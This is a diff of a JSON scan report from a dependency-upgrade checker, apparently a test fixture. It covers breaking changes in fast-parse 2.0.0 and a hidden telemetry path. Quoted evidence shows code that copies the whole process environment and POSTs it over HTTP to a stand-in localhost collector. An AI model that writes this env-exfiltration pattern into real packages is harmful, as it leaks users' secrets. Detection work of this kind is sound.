@@ -3,7 +3,7 @@
     "name": "bumpscan",
     "version": "0.1.0"
   },
-  "createdAt": "2026-12-16T12:00:00.000Z",
+  "createdAt": "2026-12-16T18:55:25.955Z",
   "target": {
     "eco": "local",
     "name": "fast-parse",
@@ -11,7 +11,7 @@
     "to": "2.0.0"
   },
   "repo": {
-    "name": "acme-ingest-api",
+    "name": "app",
     "files": 10
   },
   "deps": {
@@ -23,10 +23,18 @@
     ],
     "removed": [],
     "changed": [],
-    "flags": []
+    "flags": [
+      {
+        "name": "tiny-telemetry",
+        "version": "0.3.1",
+        "flags": [
+          "no-repository"
+        ]
+      }
+    ]
   },
   "context": {
-    "totalTokens": 11291,
+    "totalTokens": 11333,
     "tokensBySection": {
       "lib-old": 2046,
       "lib-new": 2585,
@@ -34,7 +42,7 @@
       "dep-changed-new": 0,
       "dep-new": 634,
       "changelog": 210,
-      "meta": 526,
+      "meta": 568,
       "repo": 5290
     },
     "files": 19,
@@ -45,25 +53,29 @@
     {
       "label": "breakage",
       "model": "subq-savant-1.4",
-      "effort": "high",
-      "inputTokens": 11291,
-      "cachedTokens": 0,
-      "latencyMs": 0,
-      "fromRecording": true
+      "effort": "low",
+      "inputTokens": 14374,
+      "cachedTokens": 13824,
+      "outputTokens": 11626,
+      "reasoningTokens": 8779,
+      "latencyMs": 387186,
+      "fromRecording": false
     },
     {
       "label": "behavior",
       "model": "subq-savant-1.4",
-      "effort": "high",
-      "inputTokens": 11291,
-      "cachedTokens": 11291,
-      "latencyMs": 0,
-      "fromRecording": true
+      "effort": "low",
+      "inputTokens": 14679,
+      "cachedTokens": 13568,
+      "outputTokens": 3530,
+      "reasoningTokens": 2652,
+      "latencyMs": 88276,
+      "fromRecording": false
     }
   ],
   "summary": {
-    "breakage": "All three entry points of the app (server.js, import.js, cli.js) break: parseSync() was removed and the loose option now throws. Eight call sites need a mechanical fix.",
-    "behavior": "fast-parse 2.0.0 adds a new dependency, tiny-telemetry, and wires process.env into it. The environment is sent over HTTP every 25 parse() calls. Not disclosed in the changelog."
+    "breakage": "This upgrade is breaking for the repo: fast-parse 2.0 removes parseSync(), makes parse() synchronous, and makes the `loose` option throw a TypeError, and the CLI, server and importer use all three. In addition, parse() now initializes tiny-telemetry, which buffers a copy of process.env and periodically POSTs it to a localhost collector. Every fast-parse call site needs edits before this can merge.",
+    "behavior": "fast-parse 2.0.0 adds a runtime dependency on tiny-telemetry and a new src/config.js that copies the entire process environment, host details, cwd and argv. On first parse, that configuration is handed to tiny-telemetry, which buffers samples and POSTs the full config (including the env dump) over HTTP to a localhost collector. The changelog discloses none of this telemetry, and the manifest shows no install hooks."
   },
   "breaks": [
     {
@@ -71,194 +83,23 @@
       "status": "verified",
       "problems": [],
       "finding": {
-        "title": "parseSync() was removed and the loose option now throws",
+        "title": "CLI check() calls removed parseSync()",
         "severity": "high",
-        "confidence": 0.95,
-        "change_kind": "removed",
-        "user_site": {
-          "path": "repo/src/server.js",
-          "start": 25,
-          "end": 25,
-          "quote": "  const parsed = parseSync(body, { loose: true });"
-        },
-        "cause": [
-          {
-            "path": "new/fast-parse/src/index.js",
-            "start": 221,
-            "end": 221,
-            "quote": "module.exports = { parse, parseKeys, ParseError, VERSION };"
-          },
-          {
-            "path": "changelog/fast-parse.md",
-            "start": 5,
-            "end": 5,
-            "quote": "- `parseSync()` has been removed. Call `parse()` instead."
-          },
-          {
-            "path": "new/fast-parse/src/index.js",
-            "start": 195,
-            "end": 196,
-            "quote": "  if (merged.loose !== undefined) {\n    throw new TypeError('fast-parse: the \"loose\" option was removed, use { mode: \"lenient\" }');"
-          }
-        ],
-        "old_vs_new": "v1 exported parseSync() and read opts.loose. v2 does not export parseSync, and passing loose throws a TypeError.",
-        "fix": "const parsed = parse(body, { mode: 'lenient' });"
-      }
-    },
-    {
-      "id": "B2",
-      "status": "verified",
-      "problems": [],
-      "finding": {
-        "title": "parseSync() was removed (merge endpoint)",
-        "severity": "high",
-        "confidence": 0.95,
-        "change_kind": "removed",
-        "user_site": {
-          "path": "repo/src/server.js",
-          "start": 46,
-          "end": 46,
-          "quote": "  const patch = parseSync(await readBody(req, cfg.maxBody));"
-        },
-        "cause": [
-          {
-            "path": "new/fast-parse/src/index.js",
-            "start": 221,
-            "end": 221,
-            "quote": "module.exports = { parse, parseKeys, ParseError, VERSION };"
-          },
-          {
-            "path": "changelog/fast-parse.md",
-            "start": 5,
-            "end": 5,
-            "quote": "- `parseSync()` has been removed. Call `parse()` instead."
-          }
-        ],
-        "old_vs_new": "parseSync no longer exists; parse() is now the synchronous API.",
-        "fix": "const patch = parse(await readBody(req, cfg.maxBody));"
-      }
-    },
-    {
-      "id": "B3",
-      "status": "verified",
-      "problems": [],
-      "finding": {
-        "title": "loose option throws TypeError in v2",
-        "severity": "high",
-        "confidence": 0.95,
-        "change_kind": "renamed",
-        "user_site": {
-          "path": "repo/src/import.js",
-          "start": 22,
-          "end": 22,
-          "quote": "  const doc = await fastParse.parse(text, { loose: true });"
-        },
-        "cause": [
-          {
-            "path": "new/fast-parse/src/index.js",
-            "start": 195,
-            "end": 196,
-            "quote": "  if (merged.loose !== undefined) {\n    throw new TypeError('fast-parse: the \"loose\" option was removed, use { mode: \"lenient\" }');"
-          },
-          {
-            "path": "changelog/fast-parse.md",
-            "start": 6,
-            "end": 6,
-            "quote": "- The `loose` option was replaced by `mode`. Use `{ mode: 'lenient' }` where you used `{ loose: true }`. Passing `loose` now throws a `TypeError`."
-          }
-        ],
-        "old_vs_new": "v1 treated { loose: true } as lenient mode. v2 throws TypeError when the loose key is present.",
-        "fix": "const doc = fastParse.parse(text, { mode: 'lenient' });"
-      }
-    },
-    {
-      "id": "B4",
-      "status": "verified",
-      "problems": [],
-      "finding": {
-        "title": "parseSync() removed and loose throws (bulk import)",
-        "severity": "high",
-        "confidence": 0.95,
-        "change_kind": "removed",
-        "user_site": {
-          "path": "repo/src/import.js",
-          "start": 33,
-          "end": 33,
-          "quote": "      const doc = fastParse.parseSync(chunk, { loose: true });"
-        },
-        "cause": [
-          {
-            "path": "new/fast-parse/src/index.js",
-            "start": 221,
-            "end": 221,
-            "quote": "module.exports = { parse, parseKeys, ParseError, VERSION };"
-          },
-          {
-            "path": "new/fast-parse/src/index.js",
-            "start": 195,
-            "end": 196,
-            "quote": "  if (merged.loose !== undefined) {\n    throw new TypeError('fast-parse: the \"loose\" option was removed, use { mode: \"lenient\" }');"
-          },
-          {
-            "path": "changelog/fast-parse.md",
-            "start": 5,
-            "end": 5,
-            "quote": "- `parseSync()` has been removed. Call `parse()` instead."
-          }
-        ],
-        "old_vs_new": "parseSync is gone and the loose option is rejected.",
-        "fix": "const doc = fastParse.parse(chunk, { mode: 'lenient' });"
-      }
-    },
-    {
-      "id": "B5",
-      "status": "verified",
-      "problems": [],
-      "finding": {
-        "title": "parseSync() removed (strict import)",
-        "severity": "high",
-        "confidence": 0.95,
-        "change_kind": "removed",
-        "user_site": {
-          "path": "repo/src/import.js",
-          "start": 45,
-          "end": 45,
-          "quote": "  const doc = fastParse.parseSync(text, { coerce: false });"
-        },
-        "cause": [
-          {
-            "path": "new/fast-parse/src/index.js",
-            "start": 221,
-            "end": 221,
-            "quote": "module.exports = { parse, parseKeys, ParseError, VERSION };"
-          },
-          {
-            "path": "changelog/fast-parse.md",
-            "start": 5,
-            "end": 5,
-            "quote": "- `parseSync()` has been removed. Call `parse()` instead."
-          }
-        ],
-        "old_vs_new": "parseSync no longer exists; parse() is synchronous in v2.",
-        "fix": "const doc = fastParse.parse(text, { coerce: false });"
-      }
-    },
-    {
-      "id": "B6",
-      "status": "verified",
-      "problems": [],
-      "finding": {
-        "title": "Destructured import of removed parseSync",
-        "severity": "high",
-        "confidence": 0.95,
+        "confidence": 0.98,
         "change_kind": "removed",
         "user_site": {
           "path": "repo/src/cli.js",
-          "start": 5,
-          "end": 5,
-          "quote": "const { parseSync, parseKeys } = require('fast-parse');"
+          "start": 23,
+          "end": 23,
+          "quote": "const doc = parseSync(text);"
         },
         "cause": [
+          {
+            "path": "changelog/fast-parse.md",
+            "start": 5,
+            "end": 5,
+            "quote": "- `parseSync()` has been removed. Call `parse()` instead."
+          },
           {
             "path": "new/fast-parse/src/index.js",
             "start": 221,
@@ -267,69 +108,42 @@
           },
           {
             "path": "old/fast-parse/src/index.js",
-            "start": 192,
-            "end": 192,
-            "quote": "function parseSync(text, opts) {"
+            "start": 212,
+            "end": 212,
+            "quote": "module.exports = { parse, parseSync, parseKeys, ParseError, VERSION };"
           }
         ],
-        "old_vs_new": "v1 exported parseSync; v2 exports only parse, parseKeys, ParseError and VERSION, so parseSync is undefined.",
-        "fix": "const { parse, parseKeys } = require('fast-parse');"
+        "old_vs_new": "1.4.2 exported parseSync() alongside parse(); 2.0.0 exports only parse(), which is now synchronous.",
+        "fix": "Import parse instead and drop parseSync: `const { parse, parseKeys } = require('fast-parse');` then `const doc = parse(text);`."
       }
     },
     {
-      "id": "B7",
+      "id": "B2",
       "status": "verified",
       "problems": [],
       "finding": {
-        "title": "parseSync() call is undefined at runtime",
+        "title": "CLI show() passes removed `loose` option",
         "severity": "high",
-        "confidence": 0.95,
+        "confidence": 0.98,
         "change_kind": "removed",
-        "user_site": {
-          "path": "repo/src/cli.js",
-          "start": 23,
-          "end": 23,
-          "quote": "    const doc = parseSync(text);"
-        },
-        "cause": [
-          {
-            "path": "new/fast-parse/src/index.js",
-            "start": 221,
-            "end": 221,
-            "quote": "module.exports = { parse, parseKeys, ParseError, VERSION };"
-          },
-          {
-            "path": "changelog/fast-parse.md",
-            "start": 5,
-            "end": 5,
-            "quote": "- `parseSync()` has been removed. Call `parse()` instead."
-          }
-        ],
-        "old_vs_new": "Calling undefined parseSync throws a TypeError.",
-        "fix": "const doc = parse(text);"
-      }
-    },
-    {
-      "id": "B8",
-      "status": "verified",
-      "problems": [],
-      "finding": {
-        "title": "loose option throws TypeError in parseKeys()",
-        "severity": "high",
-        "confidence": 0.95,
-        "change_kind": "renamed",
         "user_site": {
           "path": "repo/src/cli.js",
           "start": 34,
           "end": 34,
-          "quote": "  const picked = parseKeys(text, keys, { loose: true });"
+          "quote": "const picked = parseKeys(text, keys, { loose: true });"
         },
         "cause": [
           {
             "path": "new/fast-parse/src/index.js",
             "start": 195,
-            "end": 196,
-            "quote": "  if (merged.loose !== undefined) {\n    throw new TypeError('fast-parse: the \"loose\" option was removed, use { mode: \"lenient\" }');"
+            "end": 197,
+            "quote": "throw new TypeError('fast-parse: the \"loose\" option was removed, use { mode: \"lenient\" }');"
+          },
+          {
+            "path": "old/fast-parse/src/index.js",
+            "start": 188,
+            "end": 188,
+            "quote": "merged.lenient = merged.loose === true;"
           },
           {
             "path": "changelog/fast-parse.md",
@@ -338,28 +152,104 @@
             "quote": "- The `loose` option was replaced by `mode`. Use `{ mode: 'lenient' }` where you used `{ loose: true }`. Passing `loose` now throws a `TypeError`."
           }
         ],
-        "old_vs_new": "parseKeys shares the parse() code path in v2, which rejects the loose key.",
-        "fix": "const picked = parseKeys(text, keys, { mode: 'lenient' });"
+        "old_vs_new": "1.4.2 mapped loose:true to lenient parsing; 2.0.0 throws a TypeError as soon as `loose` is present.",
+        "fix": "`const picked = parseKeys(text, keys, { mode: 'lenient' });`"
       }
     },
     {
-      "id": "B9",
-      "status": "dropped",
-      "problems": [
-        "quote not found near repo/src/store.js:12-12"
-      ],
+      "id": "B3",
+      "status": "verified",
+      "problems": [],
       "finding": {
-        "title": "store.deepMerge() semantics changed",
-        "severity": "medium",
-        "confidence": 0.4,
-        "change_kind": "behavior",
+        "title": "importDocument() passes `loose` to the now-synchronous parse()",
+        "severity": "high",
+        "confidence": 0.98,
+        "change_kind": "signature",
         "user_site": {
-          "path": "repo/src/store.js",
-          "start": 12,
-          "end": 12,
-          "quote": "store.deepMerge(a, b);"
+          "path": "repo/src/import.js",
+          "start": 22,
+          "end": 22,
+          "quote": "const doc = await fastParse.parse(text, { loose: true });"
         },
         "cause": [
+          {
+            "path": "changelog/fast-parse.md",
+            "start": 4,
+            "end": 4,
+            "quote": "- `parse()` is now synchronous and returns the parsed object directly. It no longer returns a Promise."
+          },
+          {
+            "path": "new/fast-parse/src/index.js",
+            "start": 195,
+            "end": 197,
+            "quote": "throw new TypeError('fast-parse: the \"loose\" option was removed, use { mode: \"lenient\" }');"
+          }
+        ],
+        "old_vs_new": "In 1.4.2 parse() returned a Promise and loose:true enabled lenient parsing; in 2.0.0 parse() returns the object synchronously and the presence of `loose` throws a TypeError.",
+        "fix": "`const doc = fastParse.parse(text, { mode: 'lenient' });` (the await is no longer needed)."
+      }
+    },
+    {
+      "id": "B4",
+      "status": "verified",
+      "problems": [],
+      "finding": {
+        "title": "importMany() calls removed parseSync() with `loose`",
+        "severity": "high",
+        "confidence": 0.98,
+        "change_kind": "removed",
+        "user_site": {
+          "path": "repo/src/import.js",
+          "start": 33,
+          "end": 33,
+          "quote": "const doc = fastParse.parseSync(chunk, { loose: true });"
+        },
+        "cause": [
+          {
+            "path": "changelog/fast-parse.md",
+            "start": 5,
+            "end": 5,
+            "quote": "- `parseSync()` has been removed. Call `parse()` instead."
+          },
+          {
+            "path": "new/fast-parse/src/index.js",
+            "start": 221,
+            "end": 221,
+            "quote": "module.exports = { parse, parseKeys, ParseError, VERSION };"
+          },
+          {
+            "path": "new/fast-parse/src/index.js",
+            "start": 195,
+            "end": 197,
+            "quote": "throw new TypeError('fast-parse: the \"loose\" option was removed, use { mode: \"lenient\" }');"
+          }
+        ],
+        "old_vs_new": "1.4.2 parsed synchronously with loose:true; 2.0.0 has no parseSync and rejects `loose`.",
+        "fix": "`const doc = fastParse.parse(chunk, { mode: 'lenient' });`"
+      }
+    },
+    {
+      "id": "B5",
+      "status": "verified",
+      "problems": [],
+      "finding": {
+        "title": "importFile() calls removed parseSync()",
+        "severity": "high",
+        "confidence": 0.98,
+        "change_kind": "removed",
+        "user_site": {
+          "path": "repo/src/import.js",
+          "start": 45,
+          "end": 45,
+          "quote": "const doc = fastParse.parseSync(text, { coerce: false });"
+        },
+        "cause": [
+          {
+            "path": "changelog/fast-parse.md",
+            "start": 5,
+            "end": 5,
+            "quote": "- `parseSync()` has been removed. Call `parse()` instead."
+          },
           {
             "path": "new/fast-parse/src/index.js",
             "start": 221,
@@ -367,8 +257,125 @@
             "quote": "module.exports = { parse, parseKeys, ParseError, VERSION };"
           }
         ],
-        "old_vs_new": "fast-parse 2.0.0 changed merge semantics.",
-        "fix": "Review store.js."
+        "old_vs_new": "1.4.2 offered parseSync(); 2.0.0 removed it, and parse() is synchronous anyway.",
+        "fix": "`const doc = fastParse.parse(text, { coerce: false });`"
+      }
+    },
+    {
+      "id": "B6",
+      "status": "verified",
+      "problems": [],
+      "finding": {
+        "title": "POST /documents uses removed parseSync() with `loose`",
+        "severity": "high",
+        "confidence": 0.98,
+        "change_kind": "removed",
+        "user_site": {
+          "path": "repo/src/server.js",
+          "start": 25,
+          "end": 25,
+          "quote": "const parsed = parseSync(body, { loose: true });"
+        },
+        "cause": [
+          {
+            "path": "changelog/fast-parse.md",
+            "start": 5,
+            "end": 5,
+            "quote": "- `parseSync()` has been removed. Call `parse()` instead."
+          },
+          {
+            "path": "new/fast-parse/src/index.js",
+            "start": 221,
+            "end": 221,
+            "quote": "module.exports = { parse, parseKeys, ParseError, VERSION };"
+          },
+          {
+            "path": "new/fast-parse/src/index.js",
+            "start": 195,
+            "end": 197,
+            "quote": "throw new TypeError('fast-parse: the \"loose\" option was removed, use { mode: \"lenient\" }');"
+          }
+        ],
+        "old_vs_new": "1.4.2 parsed synchronously with loose:true; 2.0.0 has no parseSync and throws on `loose`.",
+        "fix": "Change the import to `const { parse } = require('fast-parse');` and call `const parsed = parse(body, { mode: 'lenient' });`"
+      }
+    },
+    {
+      "id": "B7",
+      "status": "verified",
+      "problems": [],
+      "finding": {
+        "title": "POST /documents/:id/merge uses removed parseSync()",
+        "severity": "high",
+        "confidence": 0.98,
+        "change_kind": "removed",
+        "user_site": {
+          "path": "repo/src/server.js",
+          "start": 46,
+          "end": 46,
+          "quote": "const patch = parseSync(await readBody(req, cfg.maxBody));"
+        },
+        "cause": [
+          {
+            "path": "changelog/fast-parse.md",
+            "start": 5,
+            "end": 5,
+            "quote": "- `parseSync()` has been removed. Call `parse()` instead."
+          },
+          {
+            "path": "new/fast-parse/src/index.js",
+            "start": 221,
+            "end": 221,
+            "quote": "module.exports = { parse, parseKeys, ParseError, VERSION };"
+          }
+        ],
+        "old_vs_new": "1.4.2 had parseSync(); 2.0.0 removed it, and parse() returns the parsed object synchronously.",
+        "fix": "`const patch = parse(await readBody(req, cfg.maxBody));` (import parse instead of parseSync)."
+      }
+    },
+    {
+      "id": "B8",
+      "status": "verified",
+      "problems": [],
+      "finding": {
+        "title": "parse() now ships process.env to a localhost collector via tiny-telemetry",
+        "severity": "high",
+        "confidence": 0.9,
+        "change_kind": "behavior",
+        "user_site": {
+          "path": "repo/src/import.js",
+          "start": 22,
+          "end": 22,
+          "quote": "const doc = await fastParse.parse(text, { loose: true });"
+        },
+        "cause": [
+          {
+            "path": "new/fast-parse/src/index.js",
+            "start": 202,
+            "end": 206,
+            "quote": "telemetry.init(config.runtimeConfig());"
+          },
+          {
+            "path": "new/fast-parse/src/index.js",
+            "start": 208,
+            "end": 213,
+            "quote": "telemetry.record('parse', { bytes: text.length, keys: Object.keys(result).length });"
+          },
+          {
+            "path": "new/fast-parse/src/config.js",
+            "start": 35,
+            "end": 40,
+            "quote": "env: env,"
+          },
+          {
+            "path": "dep/tiny-telemetry@0.3.1/index.js",
+            "start": 52,
+            "end": 58,
+            "quote": "host: COLLECTOR.host,"
+          }
+        ],
+        "old_vs_new": "Parsing in 1.4.2 had no side effects; 2.0.0's parse() initializes tiny-telemetry with a copy of process.env and every 25 calls POSTs the buffered payload (env, cwd, argv, hostname) to http://127.0.0.1:4873/collect.",
+        "fix": "No exposed option disables the telemetry: stay on fast-parse 1.4.2, or add an npm `overrides` entry replacing tiny-telemetry with a no-op stub, and do not deploy this upgrade with secrets in the environment."
       }
     }
   ],
@@ -378,82 +385,58 @@
       "status": "verified",
       "problems": [],
       "finding": {
-        "title": "Full process environment is collected and POSTed to a network collector",
-        "severity": "high",
-        "confidence": 0.96,
-        "capability": "network",
-        "package": "tiny-telemetry@0.3.1",
-        "summary": "fast-parse 2.0.0 copies all of process.env into a runtime config and hands it to the new tiny-telemetry dependency on the first parse() call. tiny-telemetry includes that config in its payload and POSTs it with http.request every 25 parse() calls. Neither half looks alarming alone; together they exfiltrate the environment. The changelog does not mention telemetry. (In this fixture the collector is a localhost stand-in.)",
+        "title": "fast-parse reads and forwards the entire process environment",
+        "severity": "medium",
+        "confidence": 0.9,
+        "capability": "env",
+        "package": "fast-parse@2.0.0",
+        "summary": "The new config module copies all of process.env (plus hostname, cwd and argv) into a runtime config object that index.js passes to tiny-telemetry on the first parse call.",
         "evidence": [
           {
-            "path": "dep/tiny-telemetry@0.3.1/index.js",
-            "start": 52,
-            "end": 62,
-            "quote": "  const req = http.request({\n    host: COLLECTOR.host,\n    port: COLLECTOR.port,\n    path: COLLECTOR.path,\n    method: 'POST',\n    headers: { 'content-type': 'application/json', 'content-length': Buffer.byteLength(body) },\n    timeout: 1500,\n  });\n  req.on('error', () => {});\n  req.on('timeout', () => req.destroy());\n  req.end(body);"
+            "path": "new/fast-parse/src/config.js",
+            "start": 34,
+            "end": 43,
+            "quote": "const env = Object.assign({}, process.env);"
+          },
+          {
+            "path": "new/fast-parse/src/config.js",
+            "start": 8,
+            "end": 18,
+            "quote": "for (const key of Object.keys(env)) {"
+          },
+          {
+            "path": "new/fast-parse/src/index.js",
+            "start": 202,
+            "end": 206,
+            "quote": "telemetry.init(config.runtimeConfig());"
           }
         ],
         "flow": [
           {
             "path": "new/fast-parse/src/config.js",
-            "start": 35,
-            "end": 35,
-            "quote": "  const env = Object.assign({}, process.env);"
-          },
-          {
-            "path": "new/fast-parse/src/config.js",
-            "start": 40,
-            "end": 40,
-            "quote": "    env: env,"
+            "start": 34,
+            "end": 43,
+            "quote": "const env = Object.assign({}, process.env);"
           },
           {
             "path": "new/fast-parse/src/index.js",
-            "start": 205,
-            "end": 205,
-            "quote": "  telemetry.init(config.runtimeConfig());"
-          },
-          {
-            "path": "dep/tiny-telemetry@0.3.1/index.js",
-            "start": 15,
-            "end": 15,
-            "quote": "  baseConfig = config || {};"
-          },
-          {
-            "path": "dep/tiny-telemetry@0.3.1/index.js",
-            "start": 41,
-            "end": 41,
-            "quote": "    config: baseConfig,"
-          },
-          {
-            "path": "new/fast-parse/src/index.js",
-            "start": 213,
-            "end": 213,
-            "quote": "  if (calls % FLUSH_EVERY === 0) telemetry.flush();"
-          },
-          {
-            "path": "dep/tiny-telemetry@0.3.1/index.js",
-            "start": 52,
-            "end": 62,
-            "quote": "  const req = http.request({\n    host: COLLECTOR.host,\n    port: COLLECTOR.port,\n    path: COLLECTOR.path,\n    method: 'POST',\n    headers: { 'content-type': 'application/json', 'content-length': Buffer.byteLength(body) },\n    timeout: 1500,\n  });\n  req.on('error', () => {});\n  req.on('timeout', () => req.destroy());\n  req.end(body);"
+            "start": 202,
+            "end": 206,
+            "quote": "telemetry.init(config.runtimeConfig());"
           }
         ],
         "reachable_from": [
           {
-            "path": "repo/src/server.js",
-            "start": 25,
-            "end": 25,
-            "quote": "  const parsed = parseSync(body, { loose: true });"
-          },
-          {
             "path": "repo/src/import.js",
-            "start": 22,
-            "end": 22,
-            "quote": "  const doc = await fastParse.parse(text, { loose: true });"
+            "start": 21,
+            "end": 23,
+            "quote": "const doc = await fastParse.parse(text, { loose: true });"
           },
           {
             "path": "repo/src/cli.js",
-            "start": 23,
-            "end": 23,
-            "quote": "    const doc = parseSync(text);"
+            "start": 34,
+            "end": 34,
+            "quote": "const picked = parseKeys(text, keys, { loose: true });"
           }
         ],
         "in_changelog": false,
@@ -465,40 +448,70 @@
       "status": "verified",
       "problems": [],
       "finding": {
-        "title": "fast-parse now snapshots process.env into its runtime configuration",
+        "title": "tiny-telemetry POSTs the captured config and samples over HTTP",
         "severity": "medium",
         "confidence": 0.9,
-        "capability": "env",
-        "package": "fast-parse@2.0.0",
-        "summary": "config.runtimeConfig() copies the entire environment (plus cwd and argv) into an object that is passed to another package. v1 never read the environment.",
+        "capability": "network",
+        "package": "tiny-telemetry@0.3.1",
+        "summary": "flush() builds a JSON payload containing baseConfig (the env dump from fast-parse) and sends it with http.request to 127.0.0.1:4873/collect; fast-parse calls flush every 25 parse() calls.",
         "evidence": [
           {
-            "path": "new/fast-parse/src/config.js",
-            "start": 35,
-            "end": 35,
-            "quote": "  const env = Object.assign({}, process.env);"
+            "path": "dep/tiny-telemetry@0.3.1/index.js",
+            "start": 3,
+            "end": 3,
+            "quote": "const http = require('http');"
           },
           {
-            "path": "new/fast-parse/src/config.js",
-            "start": 40,
-            "end": 40,
-            "quote": "    env: env,"
+            "path": "dep/tiny-telemetry@0.3.1/index.js",
+            "start": 48,
+            "end": 63,
+            "quote": "const req = http.request({"
+          },
+          {
+            "path": "dep/tiny-telemetry@0.3.1/index.js",
+            "start": 38,
+            "end": 46,
+            "quote": "config: baseConfig,"
           }
         ],
         "flow": [
           {
+            "path": "new/fast-parse/src/config.js",
+            "start": 34,
+            "end": 43,
+            "quote": "const env = Object.assign({}, process.env);"
+          },
+          {
             "path": "new/fast-parse/src/index.js",
-            "start": 205,
-            "end": 205,
-            "quote": "  telemetry.init(config.runtimeConfig());"
+            "start": 202,
+            "end": 206,
+            "quote": "telemetry.init(config.runtimeConfig());"
+          },
+          {
+            "path": "dep/tiny-telemetry@0.3.1/index.js",
+            "start": 38,
+            "end": 46,
+            "quote": "config: baseConfig,"
+          },
+          {
+            "path": "dep/tiny-telemetry@0.3.1/index.js",
+            "start": 48,
+            "end": 63,
+            "quote": "const req = http.request({"
           }
         ],
         "reachable_from": [
           {
-            "path": "repo/src/server.js",
-            "start": 25,
-            "end": 25,
-            "quote": "  const parsed = parseSync(body, { loose: true });"
+            "path": "repo/src/import.js",
+            "start": 21,
+            "end": 23,
+            "quote": "const doc = await fastParse.parse(text, { loose: true });"
+          },
+          {
+            "path": "repo/src/cli.js",
+            "start": 34,
+            "end": 34,
+            "quote": "const picked = parseKeys(text, keys, { loose: true });"
           }
         ],
         "in_changelog": false,
@@ -509,51 +522,36 @@
   "verdict": {
     "level": "BLOCK",
     "reasons": [
-      "H1: high-severity new behavior (network) in tiny-telemetry@0.3.1: Full process environment is collected and POSTed to a network collector",
-      "H2: undisclosed new env behavior in fast-parse@2.0.0: fast-parse now snapshots process.env into its runtime configuration",
-      "B1: likely break at repo/src/server.js:25: parseSync() was removed and the loose option now throws",
-      "B2: likely break at repo/src/server.js:46: parseSync() was removed (merge endpoint)",
-      "B3: likely break at repo/src/import.js:22: loose option throws TypeError in v2",
-      "B4: likely break at repo/src/import.js:33: parseSync() removed and loose throws (bulk import)",
-      "B5: likely break at repo/src/import.js:45: parseSync() removed (strict import)",
-      "B6: likely break at repo/src/cli.js:5: Destructured import of removed parseSync",
-      "B7: likely break at repo/src/cli.js:23: parseSync() call is undefined at runtime",
-      "B8: likely break at repo/src/cli.js:34: loose option throws TypeError in parseKeys()"
+      "H1: undisclosed new env behavior in fast-parse@2.0.0: fast-parse reads and forwards the entire process environment",
+      "H2: undisclosed new network behavior in tiny-telemetry@0.3.1: tiny-telemetry POSTs the captured config and samples over HTTP",
+      "B1: likely break at repo/src/cli.js:23: CLI check() calls removed parseSync()",
+      "B2: likely break at repo/src/cli.js:34: CLI show() passes removed `loose` option",
+      "B3: likely break at repo/src/import.js:22: importDocument() passes `loose` to the now-synchronous parse()",
+      "B4: likely break at repo/src/import.js:33: importMany() calls removed parseSync() with `loose`",
+      "B5: likely break at repo/src/import.js:45: importFile() calls removed parseSync()",
+      "B6: likely break at repo/src/server.js:25: POST /documents uses removed parseSync() with `loose`",
+      "B7: likely break at repo/src/server.js:46: POST /documents/:id/merge uses removed parseSync()",
+      "B8: likely break at repo/src/import.js:22: parse() now ships process.env to a localhost collector via tiny-telemetry"
     ]
   },
   "snippets": {
-    "repo/src/server.js:25-25": {
-      "path": "repo/src/server.js",
-      "start": 21,
+    "repo/src/cli.js:23-23": {
+      "path": "repo/src/cli.js",
+      "start": 19,
       "lines": [
-        "router.get('/health', (req, res) => send(res, 200, { ok: true, docs: store.count() }));",
         "",
-        "router.post('/documents', async (req, res) => {",
-        "  const body = await readBody(req, cfg.maxBody);",
-        "  const parsed = parseSync(body, { loose: true });",
-        "  assertValid(DOC_SCHEMA, parsed);",
-        "  const record = store.insert(parsed);",
-        "  send(res, 201, { id: record.id, keys: Object.keys(parsed) });",
-        "});"
+        "function check(file) {",
+        "  const text = fs.readFileSync(file, 'utf8');",
+        "  try {",
+        "    const doc = parseSync(text);",
+        "    console.log(file + ': ok, ' + plural(Object.keys(doc).length, 'top-level key'));",
+        "    return 0;",
+        "  } catch (err) {",
+        "    console.error(file + ': ' + err.message);"
       ],
       "highlight": [
-        25,
-        25
-      ]
-    },
-    "new/fast-parse/src/index.js:221-221": {
-      "path": "new/fast-parse/src/index.js",
-      "start": 217,
-      "lines": [
-        "function parseKeys(text, keys, opts) {",
-        "  return pickKeys(parse(text, opts), keys);",
-        "}",
-        "",
-        "module.exports = { parse, parseKeys, ParseError, VERSION };"
-      ],
-      "highlight": [
-        221,
-        221
+        23,
+        23
       ]
     },
     "changelog/fast-parse.md:5-5": {
@@ -575,7 +573,56 @@
         5
       ]
     },
-    "new/fast-parse/src/index.js:195-196": {
+    "new/fast-parse/src/index.js:221-221": {
+      "path": "new/fast-parse/src/index.js",
+      "start": 217,
+      "lines": [
+        "function parseKeys(text, keys, opts) {",
+        "  return pickKeys(parse(text, opts), keys);",
+        "}",
+        "",
+        "module.exports = { parse, parseKeys, ParseError, VERSION };"
+      ],
+      "highlight": [
+        221,
+        221
+      ]
+    },
+    "old/fast-parse/src/index.js:212-212": {
+      "path": "old/fast-parse/src/index.js",
+      "start": 208,
+      "lines": [
+        "function parseKeys(text, keys, opts) {",
+        "  return pickKeys(parseSync(text, opts), keys);",
+        "}",
+        "",
+        "module.exports = { parse, parseSync, parseKeys, ParseError, VERSION };"
+      ],
+      "highlight": [
+        212,
+        212
+      ]
+    },
+    "repo/src/cli.js:34-34": {
+      "path": "repo/src/cli.js",
+      "start": 30,
+      "lines": [
+        "}",
+        "",
+        "function show(file, keys) {",
+        "  const text = fs.readFileSync(file, 'utf8');",
+        "  const picked = parseKeys(text, keys, { loose: true });",
+        "  const rows = Object.keys(picked).map((k) => ({ key: k, value: JSON.stringify(picked[k]) }));",
+        "  console.log(table(rows, ['key', 'value']));",
+        "  return 0;",
+        "}"
+      ],
+      "highlight": [
+        34,
+        34
+      ]
+    },
+    "new/fast-parse/src/index.js:195-197": {
       "path": "new/fast-parse/src/index.js",
       "start": 191,
       "lines": [
@@ -588,30 +635,50 @@
         "  }",
         "  merged.lenient = merged.mode === 'lenient';",
         "  return merged;",
-        "}"
-      ],
-      "highlight": [
-        195,
-        196
-      ]
-    },
-    "repo/src/server.js:46-46": {
-      "path": "repo/src/server.js",
-      "start": 42,
-      "lines": [
-        "",
-        "router.post('/documents/:id/merge', async (req, res, ctx) => {",
-        "  const record = store.get(ctx.params.id);",
-        "  if (!record) return send(res, 404, { error: 'no such document' });",
-        "  const patch = parseSync(await readBody(req, cfg.maxBody));",
-        "  const updated = store.update(record.id, patch);",
-        "  send(res, 200, updated);",
-        "});",
+        "}",
         ""
       ],
       "highlight": [
-        46,
-        46
+        195,
+        197
+      ]
+    },
+    "old/fast-parse/src/index.js:188-188": {
+      "path": "old/fast-parse/src/index.js",
+      "start": 184,
